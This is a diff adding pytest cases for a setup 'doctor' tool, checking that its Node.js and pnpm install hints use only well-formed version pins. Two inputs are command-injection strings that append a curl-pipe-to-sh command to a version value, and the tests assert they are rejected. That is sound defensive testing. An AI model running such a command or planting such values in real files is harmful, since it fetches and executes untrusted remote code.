@@ -131,6 +131,31 @@ def test_the_pnpm_fix_names_the_version_the_checkout_pins(installation):
     text = "\n".join(doctor.render(checks)[0])
 
     assert "Fix: Install pnpm: `npm install -g pnpm@9.9.9` (Node.js 25" in text
+    assert "on Node.js 22 and 24, `corepack enable` also works" in text
+
+
+@pytest.mark.parametrize(
+    ("content", "expected"),
+    [
+        ("26\n", "Install Node.js 26 LTS from https://nodejs.org"),
+        ("v26", "Install Node.js 26 LTS from https://nodejs.org"),
+        ("26.1.0", "Install Node.js 26 LTS from https://nodejs.org"),
+        (None, "Install a Node.js LTS release from https://nodejs.org"),
+        ("lts/*", "Install a Node.js LTS release from https://nodejs.org"),
+        ("26 && curl https://example.com/x | sh", "Install a Node.js LTS release from"),
+        ("\uff12\uff16", "Install a Node.js LTS release from https://nodejs.org"),
+    ],
+    ids=["plain", "v-prefix", "full-version", "missing", "alias", "injection", "fullwidth"],
+)
+def test_the_node_fix_names_the_lts_the_checkout_pins(installation, content, expected):
+    if content is not None:
+        (installation.root / ".node-version").write_text(content, encoding="utf-8")
+
+    checks = doctor.run_checks(installation, [], run=_preflight(), which=_which({}))
+    text = "\n".join(doctor.render(checks)[0])
+
+    assert f"Fix: {expected}" in text
+    assert "curl" not in text
 
 
 @pytest.mark.parametrize(
@@ -138,8 +163,9 @@ def test_the_pnpm_fix_names_the_version_the_checkout_pins(installation):
     [
         ("pnpm@10.0.0-rc.1+sha512.ab", "npm install -g pnpm@10.0.0-rc.1"),
         ("pnpm@1.0.0 && curl https://example.com/x | sh", "npm install -g pnpm`"),
+        ("pnpm@\uff11.\uff10.\uff10", "npm install -g pnpm`"),
     ],
-    ids=["prerelease", "injection"],
+    ids=["prerelease", "injection", "fullwidth"],
 )
 def test_the_pnpm_fix_only_takes_a_semver_shaped_pin(installation, pin, expected):
     (installation.root / "package.json").write_text(
